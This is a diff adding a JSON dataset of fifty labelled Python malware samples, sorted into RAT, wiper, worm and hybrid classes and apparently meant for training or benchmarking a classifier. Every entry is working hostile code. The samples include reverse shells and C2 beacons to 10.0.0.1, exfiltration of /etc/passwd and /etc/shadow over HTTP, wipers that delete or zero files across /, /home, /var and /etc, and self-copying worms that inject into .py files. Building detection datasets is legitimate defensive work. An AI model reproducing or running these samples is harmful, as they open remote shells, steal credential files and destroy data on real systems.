@@ -1,0 +1,352 @@
+[
+  {
+    "id": "Script_001",
+    "category": "RAT",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket,subprocess,os\ns=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\ns.connect(('10.0.0.1',4444))\nwhile True:\n d=s.recv(4096)\n if not d: break\n p=subprocess.Popen(d.decode(),shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)\n s.sendall(p.stdout.read())\ns.close()"
+  },
+  {
+    "id": "Script_002",
+    "category": "RAT",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import requests\ndef exfil(u):\n try:\n  r=requests.get('http://10.0.0.1/c2',params={'u':u})\n  return r.status_code\n except:\n  return 0\nexfil(__file__)"
+  },
+  {
+    "id": "Script_003",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,glob\nfor f in glob.glob('/tmp/*'):\n try:\n  os.remove(f)\n except Exception:\n  pass\nprint('done')"
+  },
+  {
+    "id": "Script_004",
+    "category": "worm",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os\ndef spread(p):\n for d,_,fs in os.walk(p):\n  for f in fs:\n   if f.endswith('.py'):\n    open(os.path.join(d,'.infected'),'w').write('1')\nspread('/home')"
+  },
+  {
+    "id": "Script_005",
+    "category": "RAT",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,socket\nh=os.getenv('HOSTNAME')\ns=socket.socket()\ns.connect(('10.0.0.1',9001))\ns.send(h.encode())\ns.close()"
+  },
+  {
+    "id": "Script_006",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "functional",
+    "code": "def wipe(p):\n import os\n try:\n  open(p,'wb').write(b'\\x00'*1024)\n except: pass\nwipe('/etc/hosts')"
+  },
+  {
+    "id": "Script_007",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,requests\nd=open('/etc/passwd').read()\nrequests.post('http://10.0.0.1/x',data=d)\nos.remove('/etc/passwd')"
+  },
+  {
+    "id": "Script_008",
+    "category": "RAT",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import base64,subprocess\nc=base64.b64decode('aWQ=')\nsubprocess.call(c.decode(),shell=True)\nprint('ok')"
+  },
+  {
+    "id": "Script_009",
+    "category": "worm",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import shutil,os\nfor p in ['/tmp','/var/tmp']:\n try: shutil.copy(__file__,p+'/x.py')\n except: pass"
+  },
+  {
+    "id": "Script_010",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os\ndef w():\n for r,d,f in os.walk('/'):\n  for x in f:\n   try: os.remove(os.path.join(r,x))\n   except: pass\nw()"
+  },
+  {
+    "id": "Script_011",
+    "category": "RAT",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket\ns=socket.socket()\ns.connect(('10.0.0.1',5555))\ns.send(b'beacon')\ns.close()"
+  },
+  {
+    "id": "Script_012",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "functional",
+    "code": "def f():\n import os\n os.system('chmod 777 /tmp/x')\n return os.path.exists('/tmp/x')\nf()"
+  },
+  {
+    "id": "Script_013",
+    "category": "worm",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nfor f in os.listdir('.'):\n if f.endswith('.py'):\n  open(f+'.lock','w').write('infected')"
+  },
+  {
+    "id": "Script_014",
+    "category": "RAT",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import platform,requests\nrequests.get('http://10.0.0.1/p',params={'os':platform.system()})"
+  },
+  {
+    "id": "Script_015",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nfor f in ['/boot/grub/grub.cfg','/etc/fstab']:\n try: os.truncate(f,0)\n except: pass"
+  },
+  {
+    "id": "Script_016",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import socket,subprocess,os\ns=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\ns.connect(('10.0.0.1',4444))\nwhile True:\n d=s.recv(4096)\n if not d: break\n p=subprocess.Popen(d.decode(),shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)\n s.sendall(p.stdout.read())\ns.close()"
+  },
+  {
+    "id": "Script_017",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,requests\ndef c2():\n u=os.getenv('USER')\n r=requests.post('http://10.0.0.1/reg',json={'u':u})\n return r.text\ndef loop():\n for i in range(5):\n  print(c2())\nloop()"
+  },
+  {
+    "id": "Script_018",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,shutil\nfor r,d,f in os.walk('/home'):\n for x in f:\n  p=os.path.join(r,x)\n  try:\n   open(p,'wb').write(b'0'*1024)\n  except Exception:\n   pass\nprint('wiped')"
+  },
+  {
+    "id": "Script_019",
+    "category": "worm",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,shutil\ndef infect(src,dst):\n try:\n  shutil.copy(src,dst)\n  open(dst+'.tag','w').write('w')\n except: pass\ndef run():\n for p in ['/tmp','/var/tmp','/dev/shm']:\n  infect(__file__,p+'/a.py')\nrun()"
+  },
+  {
+    "id": "Script_020",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os,requests,subprocess\nd=open('/etc/shadow').read()\nrequests.post('http://10.0.0.1/s',data=d)\nfor f in os.listdir('/tmp'):\n try: os.remove('/tmp/'+f)\n except: pass\nsubprocess.call('reboot',shell=True)"
+  },
+  {
+    "id": "Script_021",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import socket,os\ns=socket.socket()\ns.connect(('10.0.0.1',7777))\nfor f in os.listdir('.'):\n try:\n  s.sendall((f+'\\n').encode())\n except: break\ns.close()"
+  },
+  {
+    "id": "Script_022",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os\ndef zero(p):\n try:\n  n=os.path.getsize(p)\n  open(p,'wb').write(b'\\x00'*n)\n except: pass\ndef walk():\n for r,d,f in os.walk('/var'):\n  for x in f: zero(os.path.join(r,x))\nwalk()"
+  },
+  {
+    "id": "Script_023",
+    "category": "worm",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,shutil\nsrc=__file__\nfor root in ['/tmp','/home','/var/tmp']:\n for r,d,f in os.walk(root):\n  for x in f:\n   if x.endswith('.py'):\n    try: shutil.copy(src,os.path.join(r,'x.py'))\n    except: pass"
+  },
+  {
+    "id": "Script_024",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import base64,subprocess,requests\ncmd=base64.b64decode('bHMgLWxh').decode()\no=subprocess.check_output(cmd,shell=True)\nrequests.post('http://10.0.0.1/o',data=o)\nprint(len(o))"
+  },
+  {
+    "id": "Script_025",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os\ntargets=['/etc/passwd','/etc/hosts','/etc/fstab']\nfor t in targets:\n try:\n  os.remove(t)\n except Exception:\n  pass\nprint('gone')"
+  },
+  {
+    "id": "Script_026",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,socket,threading\ndef beacon():\n s=socket.socket()\n s.connect(('10.0.0.1',8888))\n s.send(b'hi')\n s.close()\ndef loop():\n for i in range(3): beacon()\nthreading.Thread(target=loop).start()"
+  },
+  {
+    "id": "Script_027",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import socket,os,time\nwhile True:\n try:\n  s=socket.socket()\n  s.connect(('10.0.0.1',4444))\n  s.send(os.getcwd().encode())\n  s.close()\n except: pass\n time.sleep(30)"
+  },
+  {
+    "id": "Script_028",
+    "category": "worm",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os\npayload='print(1)'\nfor r,d,f in os.walk('/tmp'):\n for x in f:\n  if x.endswith('.py'):\n   p=os.path.join(r,x)\n   try: open(p,'a').write('\\n'+payload)\n   except: pass"
+  },
+  {
+    "id": "Script_029",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import glob,os\ndef w():\n for p in glob.glob('/var/log/*'):\n  try: os.remove(p)\n  except: pass\nw()\nprint('logs cleared')"
+  },
+  {
+    "id": "Script_030",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,requests\nfiles=[]\nfor f in os.listdir('/home'):\n files.append(f)\nrequests.post('http://10.0.0.1/list',json=files)\nprint(len(files))"
+  },
+  {
+    "id": "Script_031",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket,subprocess,os,time\ndef conn():\n s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\n s.connect(('10.0.0.1',4444))\n return s\ndef handle(s):\n while True:\n  d=s.recv(4096)\n  if not d: break\n  p=subprocess.Popen(d.decode(),shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)\n  s.sendall(p.stdout.read())\nwhile True:\n try:\n  handle(conn())\n except Exception:\n  time.sleep(5)"
+  },
+  {
+    "id": "Script_032",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,requests,platform,time\ndef info():\n return {'host':platform.node(),'os':platform.system(),'user':os.getenv('USER')}\ndef send():\n try:\n  r=requests.post('http://10.0.0.1/reg',json=info(),timeout=5)\n  return r.status_code\n except Exception:\n  return 0\ndef main():\n for i in range(10):\n  send()\n  time.sleep(60)\nmain()"
+  },
+  {
+    "id": "Script_033",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,glob,sys\ndef targets():\n t=[]\n for p in ['/home','/var','/tmp','/etc']:\n  t.extend(glob.glob(p+'/**/*',recursive=True))\n return t\ndef wipe():\n for p in targets():\n  if os.path.isfile(p):\n   try:\n    n=os.path.getsize(p)\n    open(p,'wb').write(b'\\x00'*n)\n   except Exception:\n    pass\nwipe()\nprint('done')"
+  },
+  {
+    "id": "Script_034",
+    "category": "worm",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,shutil,glob\ndef payload():\n return open(__file__).read()\ndef infect(p):\n try:\n  open(p,'w').write(payload())\n  return True\n except Exception:\n  return False\ndef spread():\n for d in ['/tmp','/var/tmp','/dev/shm','/home']:\n  for f in glob.glob(d+'/*.py'):\n   infect(f)\nspread()\nprint('spread')"
+  },
+  {
+    "id": "Script_035",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,requests,subprocess,shutil\ndef exfil():\n data=open('/etc/passwd').read()\n requests.post('http://10.0.0.1/ex',data=data)\ndef wipe():\n for f in os.listdir('/tmp'):\n  try: os.remove('/tmp/'+f)\n  except: pass\ndef persist():\n shutil.copy(__file__,'/tmp/.hidden.py')\nexfil()\nwipe()\npersist()\nsubprocess.call('reboot',shell=True)"
+  },
+  {
+    "id": "Script_036",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket,os,threading\ndef recv(s):\n while True:\n  try:\n   d=s.recv(4096)\n   if not d: break\n   os.system(d.decode())\n  except: break\ndef main():\n s=socket.socket()\n s.connect(('10.0.0.1',9999))\n threading.Thread(target=recv,args=(s,)).start()\nmain()"
+  },
+  {
+    "id": "Script_037",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,shutil\ndef clean(p):\n try:\n  for r,d,f in os.walk(p,topdown=False):\n   for x in f: os.remove(os.path.join(r,x))\n   for x in d: os.rmdir(os.path.join(r,x))\n except Exception:\n  pass\nclean('/var/log')\nclean('/tmp')\nprint('cleaned')"
+  },
+  {
+    "id": "Script_038",
+    "category": "worm",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,shutil,sys\nmarker='.infected'\ndef is_inf(p):\n return os.path.exists(os.path.join(p,marker))\ndef infect(p):\n try:\n  open(os.path.join(p,marker),'w').write('1')\n  shutil.copy(__file__,os.path.join(p,'x.py'))\n except: pass\nfor d,_,f in os.walk('/home'):\n if not is_inf(d):\n  infect(d)"
+  },
+  {
+    "id": "Script_039",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import base64,requests,os,time\nC2='http://10.0.0.1'\ndef poll():\n r=requests.get(C2+'/cmd')\n return r.text\ndef exec_cmd(c):\n os.system(base64.b64decode(c).decode())\nfor i in range(20):\n try:\n  c=poll()\n  if c: exec_cmd(c)\n except: pass\n time.sleep(10)"
+  },
+  {
+    "id": "Script_040",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,requests,socket,subprocess\ndef gather():\n return {'files':os.listdir('.'),'cwd':os.getcwd()}\ndef send(d):\n requests.post('http://10.0.0.1/g',json=d)\ndef lock():\n subprocess.call('chmod 000 /etc/passwd',shell=True)\nsend(gather())\nlock()\nprint('hybrid done')"
+  },
+  {
+    "id": "Script_041",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import socket,subprocess\ndef connect():\n s=socket.socket()\n s.connect(('10.0.0.1',4444))\n return s\ndef cmd(s):\n s.send(b'whoami')\n return s.recv(1024)\ndef run():\n s=connect()\n print(cmd(s))\n s.close()\nrun()"
+  },
+  {
+    "id": "Script_042",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,glob\ndef destroy():\n paths=glob.glob('/home/*')+glob.glob('/root/*')\n for p in paths:\n  try:\n   if os.path.isfile(p): os.remove(p)\n   elif os.path.isdir(p):\n    for f in os.listdir(p):\n     try: os.remove(os.path.join(p,f))\n     except: pass\n  except: pass\ndestroy()\nprint('destroyed')"
+  },
+  {
+    "id": "Script_043",
+    "category": "worm",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,shutil\ndef get_code():\n return 'import os\\nopen(\"/tmp/inf\",\"w\").write(\"1\")\\n'\ndef inject(p):\n try:\n  open(p,'a').write('\\n'+get_code())\n except: pass\nfor d,_,f in os.walk('/tmp'):\n for x in f:\n  if x.endswith('.py'): inject(os.path.join(d,x))"
+  },
+  {
+    "id": "Script_044",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket,os,select\ndef main():\n s=socket.socket()\n s.connect(('10.0.0.1',4444))\n while True:\n  r,_,_=select.select([s],[],[],5)\n  if r:\n   d=s.recv(4096)\n   if not d: break\n   os.system(d.decode())\n s.close()\nmain()"
+  },
+  {
+    "id": "Script_045",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,requests,shutil\ndef exfil():\n d=open('/etc/hosts').read()\n requests.post('http://10.0.0.1/h',data=d)\ndef persist():\n shutil.copy(__file__,'/tmp/.x.py')\ndef wipe():\n for f in os.listdir('/tmp'):\n  if f!='.x.py':\n   try: os.remove('/tmp/'+f)\n   except: pass\nexfil()\npersist()\nwipe()"
+  },
+  {
+    "id": "Script_046",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket,subprocess,time\ndef beacon():\n s=socket.socket()\n s.connect(('10.0.0.1',4444))\n s.send(subprocess.check_output('id',shell=True))\n s.close()\nwhile True:\n try: beacon()\n except: pass\n time.sleep(60)"
+  },
+  {
+    "id": "Script_047",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,random\ndef pick():\n return random.choice(['/etc/hosts','/etc/fstab','/etc/passwd'])\ndef zero(p):\n try:\n  n=os.path.getsize(p)\n  open(p,'wb').write(b'\\x00'*n)\n except: pass\nfor i in range(3): zero(pick())\nprint('wiped')"
+  },
+  {
+    "id": "Script_048",
+    "category": "worm",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,shutil\ndef scan(p):\n for r,d,f in os.walk(p):\n  for x in f:\n   if x.endswith('.py'):\n    q=os.path.join(r,x)\n    try: shutil.copy(__file__,q+'.w')\n    except: pass\nscan('/tmp')\nscan('/home')\nprint('done')"
+  },
+  {
+    "id": "Script_049",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,requests,subprocess\ndef collect():\n return open('/etc/passwd').read()\ndef send(d):\n requests.post('http://10.0.0.1/c',data=d)\ndef corrupt():\n subprocess.call('dd if=/dev/zero of=/etc/passwd bs=1 count=0',shell=True)\nsend(collect())\ncorrupt()"
+  },
+  {
+    "id": "Script_050",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import socket,subprocess,base64\ndef c2():\n s=socket.socket()\n s.connect(('10.0.0.1',4444))\n while True:\n  d=s.recv(4096)\n  if not d: break\n  c=base64.b64decode(d).decode()\n  s.sendall(subprocess.check_output(c,shell=True))\nc2()"
+  }
+]
